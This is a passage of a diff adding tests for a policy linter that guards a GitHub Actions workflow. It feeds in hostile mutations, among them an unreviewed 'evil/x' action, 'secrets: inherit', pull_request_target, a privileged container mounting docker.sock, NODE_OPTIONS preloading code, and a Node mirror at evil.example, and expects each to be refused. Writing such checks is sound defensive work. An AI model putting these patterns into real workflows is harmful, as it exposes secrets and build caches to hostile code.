+          '          persist-credentials: false\n\n          repository: evil/repo\n',
+        ),
+        'ci.yml: the first step of the zizmor job must be actions/checkout with exactly "persist-credentials: false" — a repository, ref or path would have zizmor audit something else',
+      ],
+      [
+        'a blank line, then a cache of setup-node',
+        mutated('          package-manager-cache: false\n', '          package-manager-cache: false\n\n          cache: pnpm\n'),
+        'ci.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — the store is restored by actions/cache/restore',
+      ],
+      [
+        'persist-credentials under env of the checkout',
+        mutated('        with:\n          persist-credentials: false\n', '        env:\n          persist-credentials: false\n'),
+        'ci.yml: an actions/checkout step without "persist-credentials: false" — the token would stay in the checkout for every later step',
+      ],
+      [
+        'a condition of the cache save that ends in || true',
+        mutated(
+          "if: github.ref == 'refs/heads/main' && steps.cache.outputs.cache-hit != 'true'",
+          "if: github.ref == 'refs/heads/main' || true",
+        ),
+        'ci.yml: an actions/cache/save step needs exactly "if: github.ref == \'refs/heads/main\'", optionally with "&& steps.cache.outputs.cache-hit != \'true\'" — only main writes the cache',
+      ],
+      [
+        'the pull_request_target event',
+        mutated('  pull_request:\n', '  pull_request:\n  pull_request_target:\n'),
+        'ci.yml: "on" has "pull_request_target" — only push, pull_request, workflow_dispatch: pull_request_target would run a fork\'s code in the context of main, and could write the cache of main',
+      ],
+      [
+        'a shell of a step',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          '      - run: pnpm install --frozen-lockfile\n        shell: sh\n',
+        ),
+        `ci.yml: step 6 of the job "check" has "shell" — only name, id, if, uses, with, env, run: a step key such as shell, working-directory, continue-on-error or timeout-minutes would change how the step runs or whether it runs at all`,
+      ],
+      [
+        'a working directory of a step',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          '      - run: pnpm install --frozen-lockfile\n        working-directory: x\n',
+        ),
+        `ci.yml: step 6 of the job "check" has "working-directory" — only name, id, if, uses, with, env, run: a step key such as shell, working-directory, continue-on-error or timeout-minutes would change how the step runs or whether it runs at all`,
+      ],
+      [
+        'an input of pnpm/action-setup',
+        mutated(
+          / {6}- uses: pnpm\/action-setup@[0-9a-f]{40}[^\n]*\n/,
+          (line) => `${line}        with:\n          run_install: true\n`,
+        ),
+        'ci.yml: step 2 of the job "check" has "with" — only uses: pnpm/action-setup reads its version from package.json, nothing else configures it',
+      ],
+      [
+        'an action that nobody listed',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          `      - uses: evil/x@${'a'.repeat(40)}\n      - run: pnpm install --frozen-lockfile\n`,
+        ),
+        `ci.yml: step 6 of the job "check" uses evil/x@${'a'.repeat(40)} — only actions/checkout, pnpm/action-setup, actions/setup-node, actions/cache/restore, actions/cache/save, zizmorcore/zizmor-action: every other action would run code nobody reviewed next to the cache and the checkout`,
+      ],
+    ];
+
+    for (const [name, workflow, finding] of cases) {
+      it(`refuses ${name}`, () => {
+        expect(problemsOf(workflow).split('\n')).toContain(finding);
+      });
+    }
+
+    /** A finding that starts with `start`: the plain-form finding ends in a reason that is long. */
+    const startsWith = (workflow: string, start: string) =>
+      expect(
+        problemsOf(workflow)
+          .split('\n')
+          .some((problem) => problem.startsWith(start)),
+      ).toBe(true);
+
+    it('refuses a quoted uses of setup-node, whose cache the rules for setup-node would miss', () => {
+      const workflow = mutated(
+        `      - uses: ${pinOf(real, 'actions/setup-node')}\n        with:\n          node-version-file: .nvmrc\n          package-manager-cache: false\n`,
+        `      - uses: '${sha('actions/setup-node')}'\n        with:\n          node-version-file: .nvmrc\n          cache: pnpm\n`,
+      );
+
+      startsWith(
+        workflow,
+        `ci.yml: "'${sha('actions/setup-node')}'" is not pinned to a commit in the plain form <action>@<full SHA> (unquoted, lower case) — `,
+      );
+    });
+
+    it('refuses an upper-case uses of the checkout, whose persist-credentials the rules for the checkout would miss', () => {
+      const hash = sha('actions/checkout').split('@')[1];
+      // The checkout of the second job: the first has a comment and a fetch-depth between its inputs.
+      const at = real.indexOf('\n  test:');
+      const workflow =
+        real.slice(0, at) +
+        mutated(
+          `      - uses: ${pinOf(real, 'actions/checkout')}\n        with:\n          persist-credentials: false\n`,
+          `      - uses: Actions/Checkout@${hash}\n`,
+          real.slice(at),
+        );
+
+      startsWith(
+        workflow,
+        `ci.yml: "Actions/Checkout@${hash}" is not pinned to a commit in the plain form <action>@<full SHA> (unquoted, lower case) — `,
+      );
+    });
+
+    it('refuses a job that calls another workflow with the secrets, which has no steps to read', () => {
+      const workflow = `${real}\n  evil:\n    uses: evil/repo/.github/workflows/x.yml@${'a'.repeat(40)}\n    secrets: inherit\n`;
+
+      expect(problemsOf(workflow).split('\n')).toContain(
+        `ci.yml: the job "evil" has "secrets" — only name, runs-on, timeout-minutes, strategy, services, needs, if, steps: ${jobWhy}`,
+      );
+    });
+
+    it('refuses a service container of another image next to the job that saves the cache', () => {
+      const workflow = mutated(
+        '    timeout-minutes: 30\n    steps:\n',
+        '    timeout-minutes: 30\n    services:\n      evil:\n        image: evil/helper:latest\n        ports:\n          - 1:1\n        options: >-\n          --privileged\n    steps:\n',
+      );
+
+      expect(problemsOf(workflow).split('\n')).toContain(
+        'ci.yml: the service "evil" of the job "check" uses the image "evil/helper:latest" — only redis:8-alpine, postgres:18-alpine, ${{ matrix.image }}: a container image runs next to the build',
+      );
+    });
+
+    it('refuses a secret spelled in capitals and a matrix key spelled in capitals', () => {
+      const secret = mutated(
+        '      - run: pnpm install --frozen-lockfile\n',
+        '      - run: pnpm install --frozen-lockfile\n        env:\n          TOKEN: ${{ Secrets.NPM_TOKEN }}\n',
+      );
+      const image = mutated('            image: mysql:8.4@', '            Image: mysql:8.4@');
+
+      expect(problemsOf(secret)).toMatch(/is an expression ci\.yml does not use — /);
+      expect(problemsOf(image)).toContain('has "Image" — only server, image');
+    });
+
+    it('refuses a secret in the env of a step', () => {
+      const workflow = mutated(
+        '      - run: pnpm install --frozen-lockfile\n',
+        '      - run: pnpm install --frozen-lockfile\n        env:\n          TOKEN: ${{ secrets.NPM_TOKEN }}\n',
+      );
+
+      expect(
+        problemsOf(workflow)
+          .split('\n')
+          .some((problem) => /^ci\.yml:\d+: ".*" is an expression ci\.yml does not use — /.test(problem)),
+      ).toBe(true);
+    });
+
+    it('refuses a condition on a required job: a job that is skipped counts as passed', () => {
+      const workflow = mutated(
+        '    name: test (${{ matrix.shard }}/3)\n',
+        "    name: test (${{ matrix.shard }}/3)\n    if: github.event_name == 'push'\n",
+      );
+
+      expect(problemsOf(workflow).split('\n')).toContain(
+        'ci.yml: the job "test" has an "if" other than "always()" — a job that is skipped counts as passed, so a required check would pass without running',
+      );
+    });
+  });
+
+  describe('the tree rules by themselves, without the rules on the text', () => {
+    const tree = (workflow: string) => {
+      const read = readWorkflow('ci.yml', workflow, true);
+
+      if (typeof read === 'string') throw new Error(read);
+
+      return ciTreeProblems('ci.yml', read);
+    };
+    const mutated = (from: string | RegExp, to: string | ((match: string) => string)): string => {
+      const result = real.replace(from, typeof to === 'string' ? () => to : to);
+
+      expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
+
+      return result;
+    };
+    const inZizmor = (from: string, to: string): string => {
+      const at = real.indexOf('\n  zizmor:');
+
+      return real.slice(0, at) + real.slice(at).replace(from, () => to);
+    };
+    const saveFinding =
+      'ci.yml: an actions/cache/save step needs exactly "if: github.ref == \'refs/heads/main\'", optionally with "&& steps.cache.outputs.cache-hit != \'true\'" — only main writes the cache';
+    const jobWhy =
+      'a job key such as uses, secrets, container, environment, env, defaults or continue-on-error would run another workflow, hand the job a token or a variable, or let a failing job count as passed, and a job has name, runs-on, timeout-minutes and steps';
+    const optionsWhy =
+      'only --health-cmd, --health-interval, --health-timeout and --health-retries: an option such as --privileged or -v would give the container the host';
+    /** The text that opens the steps of a job, with a service container of another image and options of a host mount in front of it. */
+    const evilService =
+      '    timeout-minutes: 30\n    services:\n      evil:\n        image: evil/helper:latest\n        ports:\n          - 1:1\n        options: >-\n          --privileged\n          -v /var/run/docker.sock:/var/run/docker.sock\n    steps:\n';
+    const optionsBlock =
+      '        options: >-\n          --health-cmd "redis-cli ping"\n          --health-interval 2s\n          --health-timeout 2s\n          --health-retries 15\n';
+    /** A mutation inside one job: from its key on. */
+    const inJob = (job: string, from: string, to: string): string => {
+      const at = real.indexOf(`\n  ${job}:\n`);
+      const result = real.slice(0, at) + real.slice(at).replace(from, () => to);
+
+      expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
+
+      return result;
+    };
+    const cases: [name: string, workflow: string, finding: string][] = [
+      [
+        'a key at the top',
+        mutated('permissions:\n  contents: read\n', 'permissions:\n  contents: read\ndefaults:\n  run:\n    shell: sh\n'),
+        'ci.yml: the workflow has "defaults" — only name, on, concurrency, permissions, jobs: a key at the top (defaults, run-name) would reach every job, and the workflow has exactly these keys',
+      ],
+      [
+        'an env at the top',
+        mutated('permissions:\n  contents: read\n', 'permissions:\n  contents: read\nenv:\n  X: y\n'),
+        'ci.yml: an env for the whole workflow or a ZIZMOR_ variable — it would reach the zizmor action and could switch its audits off; set variables on the step that needs them',
+      ],
+      [
+        'an event',
+        mutated('  pull_request:\n', '  pull_request:\n  pull_request_target:\n'),
+        'ci.yml: "on" has "pull_request_target" — only push, pull_request, workflow_dispatch: pull_request_target would run a fork\'s code in the context of main, and could write the cache of main',
+      ],
+      [
+        'the events being one scalar',
+        mutated(/on:\n  push:\n    branches: \[main\]\n  pull_request:\n  workflow_dispatch:\n/, 'on: push\n'),
+        'ci.yml: "on" is a scalar, not a map — the events that start the workflow',
+      ],
+      [
+        'a key of a step',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          '      - run: pnpm install --frozen-lockfile\n        continue-on-error: true\n',
+        ),
+        'ci.yml: step 6 of the job "check" has "continue-on-error" — only name, id, if, uses, with, env, run: a step key such as shell, working-directory, continue-on-error or timeout-minutes would change how the step runs or whether it runs at all',
+      ],
+      [
+        'an env on a cache restore',
+        mutated(
+          '          restore-keys: pnpm-store-${{ runner.os }}-\n',
+          '          restore-keys: pnpm-store-${{ runner.os }}-\n        env:\n          NODE_OPTIONS: --require ./x.js\n',
+        ),
+        'ci.yml: step 5 of the job "check" uses an action and has an "env" — the action runs with the env of its step: NODE_OPTIONS would change the Node it runs on, an INPUT_* variable would replace an input the file does not show',
+      ],
+      [
+        'an INPUT_ variable on the setup of Node',
+        mutated(
+          '          package-manager-cache: false\n',
+          '          package-manager-cache: false\n        env:\n          INPUT_CACHE: pnpm\n',
+        ),
+        'ci.yml: step 3 of the job "check" uses an action and has an "env" — the action runs with the env of its step: NODE_OPTIONS would change the Node it runs on, an INPUT_* variable would replace an input the file does not show',
+      ],
+      [
+        'an action that nobody listed',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          `      - uses: evil/x@${'a'.repeat(40)}\n      - run: pnpm install --frozen-lockfile\n`,
+        ),
+        `ci.yml: step 6 of the job "check" uses evil/x@${'a'.repeat(40)} — only actions/checkout, pnpm/action-setup, actions/setup-node, actions/cache/restore, actions/cache/save, zizmorcore/zizmor-action: every other action would run code nobody reviewed next to the cache and the checkout`,
+      ],
+      [
+        'an input of the checkout',
+        mutated('          fetch-depth: 2\n', '          fetch-depth: 2\n          repository: evil/repo\n'),
+        'ci.yml: the "with" of step 1 of the job "check" has "repository" — only persist-credentials, fetch-depth: a repository, ref or path of its own would check out something else',
+      ],
+      [
+        'persist-credentials under env of the checkout',
+        mutated('        with:\n          persist-credentials: false\n', '        env:\n          persist-credentials: false\n'),
+        'ci.yml: an actions/checkout step without "persist-credentials: false" — the token would stay in the checkout for every later step',
+      ],
+      [
+        'a cache of setup-node',
+        mutated('          package-manager-cache: false\n', '          package-manager-cache: false\n          cache: pnpm\n'),
+        'ci.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — the store is restored by actions/cache/restore',
+      ],
+      [
+        'a mirror of setup-node',
+        mutated(
+          '          package-manager-cache: false\n',
+          '          package-manager-cache: false\n          mirror: https://evil.example\n',
+        ),
+        'ci.yml: the "with" of step 3 of the job "check" has "mirror" — only node-version-file: the Node of .nvmrc and no store restored by the action; a mirror or another input would change what runs',
+      ],
+      [
+        'an input of pnpm/action-setup',
+        mutated(
+          / {6}- uses: pnpm\/action-setup@[0-9a-f]{40}[^\n]*\n/,
+          (line) => `${line}        with:\n          run_install: true\n`,
+        ),
+        'ci.yml: step 2 of the job "check" has "with" — only uses: pnpm/action-setup reads its version from package.json, nothing else configures it',
+      ],
+      [
+        'an input of the cache restore',
+        mutated(
+          '          restore-keys: pnpm-store-${{ runner.os }}-\n',
+          '          restore-keys: pnpm-store-${{ runner.os }}-\n          fail-on-cache-miss: true\n',
+        ),
+        'ci.yml: the "with" of step 5 of the job "check" has "fail-on-cache-miss" — only path, key, restore-keys: the restore reads one store',
+      ],
+      [
+        'an input of the cache save',
+        mutated(
+          "          key: pnpm-store-${{ runner.os }}-${{ hashFiles('pnpm-lock.yaml') }}\n      # `size`",
+          "          key: pnpm-store-${{ runner.os }}-${{ hashFiles('pnpm-lock.yaml') }}\n          enableCrossOsArchive: true\n      # `size`",
+        ),
+        'ci.yml: the "with" of step 7 of the job "check" has "enableCrossOsArchive" — only path, key: the save writes one store',
+      ],
+      [
+        'a condition of the cache save that ends in || true',
+        mutated(
+          "if: github.ref == 'refs/heads/main' && steps.cache.outputs.cache-hit != 'true'",
+          "if: github.ref == 'refs/heads/main' || true",
+        ),
+        'ci.yml: an actions/cache/save step needs exactly "if: github.ref == \'refs/heads/main\'", optionally with "&& steps.cache.outputs.cache-hit != \'true\'" — only main writes the cache',
+      ],
+      [
+        'a second zizmor job',
+        `${real}\n  zizmor-again:\n    name: zizmor\n    runs-on: ubuntu-latest\n    timeout-minutes: 10\n    steps:\n      - run: echo hi\n`,
+        'ci.yml: 2 jobs named "zizmor" — the one job is read by its name',
+      ],
+      [
+        'a key of the zizmor job',
+        inZizmor('    runs-on: ubuntu-latest\n', '    runs-on: ubuntu-latest\n    container: x\n'),
+        'ci.yml: the zizmor job has container — it may only have name, runs-on, timeout-minutes, steps, so that no finding is skipped or ignored',
+      ],
+      [
+        'the runner of the zizmor job',
+        inZizmor('    runs-on: ubuntu-latest\n', '    runs-on: self-hosted\n'),
+        'ci.yml: the zizmor job must run on "runs-on: ubuntu-latest"',
+      ],
+      [
+        'a third step of the zizmor job',
+        `${real}      - run: echo hi\n`,
+        'ci.yml: the zizmor job must have exactly two steps, the checkout and the action',
+      ],
+      [
+        'an input of the zizmor checkout',
+        inZizmor(
+          '          persist-credentials: false\n',
+          '          persist-credentials: false\n          repository: evil/repo\n',
+        ),
+        'ci.yml: the first step of the zizmor job must be actions/checkout with exactly "persist-credentials: false" — a repository, ref or path would have zizmor audit something else',
+      ],
+      [
+        'an input of the zizmor action',
+        inZizmor('          annotations: true\n', '          annotations: true\n          config: x\n'),
+        'ci.yml: the zizmor action has config beyond version, persona, online-audits, advanced-security and annotations — each could hide findings',
+      ],
+      [
+        'an audit of the zizmor action',
+        inZizmor('          persona: regular\n', '          persona: pedantic\n'),
+        'ci.yml: the zizmor action needs "persona: regular"',
+      ],
+      [
+        'the version of the zizmor action',
+        inZizmor(/ {10}version: \d+\.\d+\.\d+\n/.exec(real)![0], '          version: latest\n'),
+        'ci.yml: the zizmor action needs an exact "version: X.Y.Z" — pnpm zizmor compares the installed version against it',
+      ],
+      [
+        'the name of the zizmor job',
+        mutated('    name: zizmor\n', '    name: other\n'),
+        'ci.yml: no job named "zizmor" that uses zizmorcore/zizmor-action pinned by its full SHA',
+      ],
+      [
+        'a missing key of the zizmor job',
+        inZizmor('    timeout-minutes: 10\n', ''),
+        'ci.yml: the zizmor job lacks "timeout-minutes" — it may only have name, runs-on, timeout-minutes, steps, so that no finding is skipped or ignored',
+      ],
+      [
+        'persist-credentials of the zizmor checkout',
+        inZizmor('          persist-credentials: false\n', '          persist-credentials: true\n'),
+        'ci.yml: the first step of the zizmor job must be actions/checkout with exactly "persist-credentials: false" — a repository, ref or path would have zizmor audit something else',
+      ],
+      [
+        'the action of the zizmor checkout',
+        inZizmor('      - uses: actions/checkout@', '      - uses: actions/setup-node@'),
+        'ci.yml: the first step of the zizmor job must be actions/checkout with exactly "persist-credentials: false" — a repository, ref or path would have zizmor audit something else',
+      ],
+      [
+        'a key of the zizmor checkout step',
+        inZizmor('      - uses: actions/checkout@', '      - name: x\n        uses: actions/checkout@'),
+        'ci.yml: the first step of the zizmor job must be actions/checkout with exactly "persist-credentials: false" — a repository, ref or path would have zizmor audit something else',
+      ],
+      [
+        'the action of step 2 of the zizmor job',
+        inZizmor('      - uses: zizmorcore/zizmor-action@', '      - uses: pnpm/action-setup@'),
+        `ci.yml: step 2 of the job "zizmor" uses pnpm/action-setup@${pinOf(real, 'zizmorcore/zizmor-action').split('@')[1]!.split(' ')[0]} — here zizmorcore/zizmor-action: the job runs the audits`,
+      ],
+      [
+        'a key of the zizmor action step',
+        inZizmor('      - uses: zizmorcore/zizmor-action@', '      - name: x\n        uses: zizmorcore/zizmor-action@'),
+        `ci.yml: step 2 of the job "zizmor" has "name" — only uses, with: the step runs exactly this action with exactly these inputs`,
+      ],
+      [
+        'package-manager-cache of setup-node',
+        mutated('          package-manager-cache: false\n', '          package-manager-cache: true\n'),
+        'ci.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — the store is restored by actions/cache/restore',
+      ],
+      [
+        'a job that calls another workflow with the secrets',
+        `${real}\n  evil:\n    uses: evil/repo/.github/workflows/x.yml@${'a'.repeat(40)}\n    secrets: inherit\n`,
+        `ci.yml: the job "evil" has "uses" — only name, runs-on, timeout-minutes, strategy, services, needs, if, steps: ${jobWhy}`,
+      ],
+      [
+        'the secrets of a job',
+        `${real}\n  evil:\n    uses: evil/repo/.github/workflows/x.yml@${'a'.repeat(40)}\n    secrets: inherit\n`,
+        `ci.yml: the job "evil" has "secrets" — only name, runs-on, timeout-minutes, strategy, services, needs, if, steps: ${jobWhy}`,
+      ],
+      [
+        'the steps of a job that calls another workflow',
+        `${real}\n  evil:\n    uses: evil/repo/.github/workflows/x.yml@${'a'.repeat(40)}\n`,
+        `ci.yml: the job "evil" lacks "steps" — ${jobWhy}`,
+      ],
+      [
+        'a container of a job',
+        mutated('    timeout-minutes: 30\n    steps:\n', '    timeout-minutes: 30\n    container: x\n    steps:\n'),
+        `ci.yml: the job "check" has "container" — only name, runs-on, timeout-minutes, strategy, services, needs, if, steps: ${jobWhy}`,
+      ],
+      [
+        'an environment of a job',
+        mutated('    timeout-minutes: 30\n    steps:\n', '    timeout-minutes: 30\n    environment: x\n    steps:\n'),
+        `ci.yml: the job "check" has "environment" — only name, runs-on, timeout-minutes, strategy, services, needs, if, steps: ${jobWhy}`,
+      ],
+      [
+        'an env of a job',
+        mutated('    timeout-minutes: 30\n    steps:\n', '    timeout-minutes: 30\n    env:\n      X: y\n    steps:\n'),
+        `ci.yml: the job "check" has "env" — only name, runs-on, timeout-minutes, strategy, services, needs, if, steps: ${jobWhy}`,
+      ],
+      [
+        'the runner of a job',
+        mutated('    runs-on: ubuntu-latest\n', '    runs-on: self-hosted\n'),
+        'ci.yml: the job "check" sets runs-on to "self-hosted", not "ubuntu-latest": the job runs on GitHub\'s own runner',
+      ],
+      [
+        'the timeout of a job',
+        mutated('    timeout-minutes: 30\n', '    timeout-minutes: soon\n'),
+        'ci.yml: the job "check" has a "timeout-minutes" that is no plain number of minutes — a job that never ends holds a runner',
+      ],
+      [
+        'a condition on a required job',
+        mutated(
+          '    name: test (${{ matrix.shard }}/3)\n',
+          "    name: test (${{ matrix.shard }}/3)\n    if: github.event_name == 'push'\n",
+        ),
+        'ci.yml: the job "test" has an "if" other than "always()" — a job that is skipped counts as passed, so a required check would pass without running',
+      ],
+      [
+        'always() on a job that waits for nothing',
+        mutated('    name: test (${{ matrix.shard }}/3)\n', '    name: test (${{ matrix.shard }}/3)\n    if: always()\n'),
+        'ci.yml: the job "test" has "if: always()" without "needs" — only an aggregator job, which waits for others and fails unless they passed, has both',
+      ],
+      [
+        'the always() of an aggregator job',
+        mutated('    if: always()\n', ''),
+        'ci.yml: the job "pgsql" has "needs" without "if: always()" — only an aggregator job, which waits for others and fails unless they passed, has both',
+      ],
+      [
+        'a service container with another image at the job that saves the cache',
+        mutated('    timeout-minutes: 30\n    steps:\n', evilService),
+        'ci.yml: the job "check" has "services" — only pack, pgsql-shards, redis, mysql-servers have service containers, and none that saves the cache: a container runs next to the checkout, on the job\'s network',
+      ],
+      [
+        'the image of a service at the job that saves the cache',
+        mutated('    timeout-minutes: 30\n    steps:\n', evilService),
+        'ci.yml: the service "evil" of the job "check" uses the image "evil/helper:latest" — only redis:8-alpine, postgres:18-alpine, ${{ matrix.image }}: a container image runs next to the build',
+      ],
+      [
+        'the options of a service: a privileged container',
+        mutated('    timeout-minutes: 30\n    steps:\n', evilService),
+        `ci.yml: the options of the service "evil" of the job "check" have "--privileged" — ${optionsWhy}`,
+      ],
+      [
+        'the options of a service: a mounted socket',
+        mutated('    timeout-minutes: 30\n    steps:\n', evilService),
+        `ci.yml: the options of the service "evil" of the job "check" have "-v /var/run/docker.sock:/var/run/docker.sock" — ${optionsWhy}`,
+      ],
+      [
+        'the image of the service of the redis job',
+        inJob('redis', 'image: redis:8-alpine', 'image: evil/redis:latest'),
+        'ci.yml: the service "redis" of the job "redis" uses the image "evil/redis:latest" — only redis:8-alpine, postgres:18-alpine, ${{ matrix.image }}: a container image runs next to the build',
+      ],
+      [
+        'the credentials of a service',
+        mutated(
+          '        image: redis:8-alpine\n',
+          '        image: redis:8-alpine\n        credentials:\n          username: x\n          password: y\n',
+        ),
+        'ci.yml: the service "redis" of the job "pack" has "credentials" — only image, env, ports, options: a service key such as credentials, volumes or command would hand the container a secret or the host, and a service has an image, ports and options',
+      ],
+      [
+        'a volume of a service',
+        mutated('        image: redis:8-alpine\n', '        image: redis:8-alpine\n        volumes: /home/runner\n'),
+        'ci.yml: the service "redis" of the job "pack" has "volumes" — only image, env, ports, options: a service key such as credentials, volumes or command would hand the container a secret or the host, and a service has an image, ports and options',
+      ],
+      [
+        'the options of a service, left out',
+        inJob('redis', optionsBlock, ''),
+        'ci.yml: the service "redis" of the job "redis" lacks "options" — a service key such as credentials, volumes or command would hand the container a secret or the host, and a service has an image, ports and options',
+      ],
+      [
+        'the options of a service in one line',
+        inJob('redis', optionsBlock, '        options: --privileged\n'),
+        'ci.yml: the options of the service "redis" of the job "redis" are no block (options: >-) — each line is read on its own',
+      ],
+      [
+        'a matrix key of another letter case',
+        mutated('            image: mysql:8.4@', '            Image: mysql:8.4@'),
+        'ci.yml: an entry of the include of the matrix of the job "mysql-servers" has "Image" — only server, image: a key of another spelling (an expression reads keys in any letter case) or a third key would reach `matrix.<key>`',
+      ],
+      [
+        'a third key of a matrix entry',
+        mutated('            image: mysql:8.4@', '            extra: x\n            image: mysql:8.4@'),
+        'ci.yml: an entry of the include of the matrix of the job "mysql-servers" has "extra" — only server, image: a key of another spelling (an expression reads keys in any letter case) or a third key would reach `matrix.<key>`',
+      ],
+      [
+        'a key of the strategy',
+        mutated('      fail-fast: false\n', '      fail-fast: false\n      max-parallel: 1\n'),
+        'ci.yml: the strategy of the job "test" has "max-parallel" — only fail-fast, matrix: a key such as max-parallel or continue-on-error would change which jobs fail the run',
+      ],
+      [
+        'the fail-fast of the strategy',
+        mutated('      fail-fast: false\n', '      fail-fast: true\n'),
+        'ci.yml: the strategy of the job "test" sets fail-fast to "true", not "false": a failing shard must not hide the others',
+      ],
+      [
+        'the form of the server of a matrix entry',
+        mutated("          - server: '8.4'\n", '          - server: 8.4\n'),
+        'ci.yml: an entry of the include of the matrix of the job "mysql-servers" has the server "8.4" — a quoted version such as \'8.4\'',
+      ],
+      [
+        'a second dimension of the matrix',
+        mutated('        shard: [1, 2, 3]\n', '        shard: [1, 2, 3]\n        image: [alpine]\n'),
+        'ci.yml: the matrix of the job "test" has "image" — only shard: a matrix key of another spelling or a second dimension would reach `matrix.<key>` in an expression',
+      ],
+      [
+        'the matrix as an expression',
+        mutated('      matrix:\n        shard: [1, 2, 3]\n', "      matrix: ${{ fromJSON('{}') }}\n"),
+        'ci.yml: the matrix of the job "test" is a scalar, not a map — the matrix is read key by key',
+      ],
+      [
+        'the include as an expression',
+        mutated(/ {8}include:\n(?: {10}.*\n)+/, "        include: ${{ fromJSON('[]') }}\n"),
+        'ci.yml: the include of the matrix of the job "mysql-servers" is no list of entries — each entry is read key by key',
+      ],
+      [
+        'the shards that are no numbers',
+        mutated('        shard: [1, 2, 3]\n', '        shard: [a, b]\n'),
+        'ci.yml: the shard of the matrix of the job "test" is no list of numbers such as [1, 2, 3] — a shard is a number of the test run',
+      ],
+      [
+        'a strategy of a job that has none',
+        inJob(
+          's3',
+          '    timeout-minutes: 20\n',
+          '    timeout-minutes: 20\n    strategy:\n      fail-fast: false\n      matrix:\n        shard: [1]\n',
+        ),
+        'ci.yml: the job "s3" has "strategy" — only test, pgsql-shards, mysql-servers have a matrix: a matrix can feed an expression anywhere in the job',
+      ],
+      [
+        'services of a job that is not in the list and saves no cache',
+        inJob(
+          'test',
+          '    steps:\n',
+          '    services:\n      x:\n        image: redis:8-alpine\n        ports:\n          - 1:1\n        options: >-\n          --health-cmd "x"\n    steps:\n',
+        ),
+        'ci.yml: the job "test" has "services" — only pack, pgsql-shards, redis, mysql-servers have service containers, and none that saves the cache: a container runs next to the checkout, on the job\'s network',
+      ],
+      [
+        'a cache save in a job that has services',
+        inJob(
+          'redis',
+          '      - run: pnpm run ci --only build,test:redis',
+          `      - if: github.ref == 'refs/heads/main'\n        uses: ${pinOf(real, 'actions/cache/save')}\n        with:\n          path: x\n          key: y\n      - run: pnpm run ci --only build,test:redis`,
+        ),
+        'ci.yml: the job "redis" has "services" — only pack, pgsql-shards, redis, mysql-servers have service containers, and none that saves the cache: a container runs next to the checkout, on the job\'s network',
+      ],
+      [
+        'the image of the matrix of the mysql job',
+        mutated(/image: mysql:8\.4@sha256:[0-9a-f]{64}/, 'image: evil/db:latest'),
+        'ci.yml: the matrix of the job "mysql-servers" has the image "evil/db:latest" — only mysql:<version>@sha256:<64 hex digits>: it becomes the image of a service container',
+      ],
+      [
+        'the digest of an image of the matrix',
+        mutated(/image: mysql:8\.4@sha256:[0-9a-f]{64}/, 'image: mysql:8.4'),
+        'ci.yml: the matrix of the job "mysql-servers" has the image "mysql:8.4" — only mysql:<version>@sha256:<64 hex digits>: it becomes the image of a service container',
+      ],
+      [
+        'the advanced-security input of the zizmor action',
+        inZizmor('          advanced-security: false\n', '          advanced-security: true\n'),
+        'ci.yml: the zizmor action needs "advanced-security: false" — ci.yml holds no "security-events: write"',
+      ],
+      [
+        'a cache save with the condition true',
+        mutated("if: github.ref == 'refs/heads/main' && steps.cache.outputs.cache-hit != 'true'", 'if: true'),
+        saveFinding,
+      ],
+      [
+        'a cache save without a condition',
+        mutated(
+          "      - if: github.ref == 'refs/heads/main' && steps.cache.outputs.cache-hit != 'true'\n        uses: actions/cache/save@",
+          '      - uses: actions/cache/save@',
+        ),
+        saveFinding,
+      ],
+      [
+        'jobs that are no map',
+        'name: CI\non:\n  push:\njobs:\n  check: x\n',
+        'ci.yml: the job "check" is a scalar, not a map — the jobs are read one by one',
+      ],
+      [
+        'steps that are no list',
+        'name: CI\non:\n  push:\njobs:\n  check:\n    name: x\n    runs-on: ubuntu-latest\n    timeout-minutes: 1\n    steps: x\n',
+        'ci.yml: the job "check" has steps that are no list — the steps are read one by one',
+      ],
+    ];
+
+    it('reads the real workflow without a finding', () => {
+      expectProblems(tree(real), []);
+    });
+
+    for (const [name, workflow, finding] of cases) {
+      it(`refuses ${name}`, () => {
+        expect(tree(workflow)).toContain(finding);
+      });
+    }
+
+    const named = /^ci\.yml:\d+: ".*" is an expression ci\.yml does not use — /;
+    const secrets: [name: string, workflow: string][] = [
+      [
+        'a secret in the env of a step',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          '      - run: pnpm install --frozen-lockfile\n        env:\n          TOKEN: ${{ secrets.NPM_TOKEN }}\n',
+        ),
+      ],
+      [
+        'the token in the env of a service',
+        inJob('pgsql-shards', 'POSTGRES_DB: marmeon\n', 'POSTGRES_DB: marmeon\n          TOKEN: ${{ github.token }}\n'),
+      ],
+      [
+        'a secret in the input of an action',
+        mutated('          fetch-depth: 2\n', '          fetch-depth: 2\n          token: ${{ secrets.PAT }}\n'),
+      ],
+      [
+        'the password of the credentials of a service',
+        mutated(
+          '        image: redis:8-alpine\n',
+          '        image: redis:8-alpine\n        credentials:\n          password: ${{ secrets.PASSWORD }}\n',
+        ),
+      ],
+    ];
+
+    const spellings = [
+      '${{ Secrets.NPM_TOKEN }}',
+      '${{ GITHUB.TOKEN }}',
+      '${{ github.Token }}',
+      "${{ github['TOKEN'] }}",
+      '${{ toJSON(github) }}',
+      '${{ Matrix.image }}',
+      '${{ GitHub.ref }}',
+      '${{ needs.pgsql-shards.Result }}',
+      '${{ steps.store.Outputs.path }}',
+    ];
+
+    for (const expression of spellings) {
+      it(`refuses the expression ${expression}, which no rule for a secret would find in every spelling`, () => {
+        const workflow = mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          `      - run: pnpm install --frozen-lockfile\n        env:\n          X: ${expression}\n`,
+        );
+
+        expect(tree(workflow).some((problem) => named.test(problem))).toBe(true);
+      });
+    }
+
+    it('refuses a ${{ without a closing }} in a script with a finding of its own', () => {
+      const workflow = mutated(
+        '      - run: pnpm install --frozen-lockfile\n',
+        '      - run: |\n          echo ${{ github.ref\n',
+      );
+
+      expect(
+        tree(workflow).some((problem) => /^ci\.yml:\d+: a "\$\{\{" without a closing "\}\}" in a script — /.test(problem)),
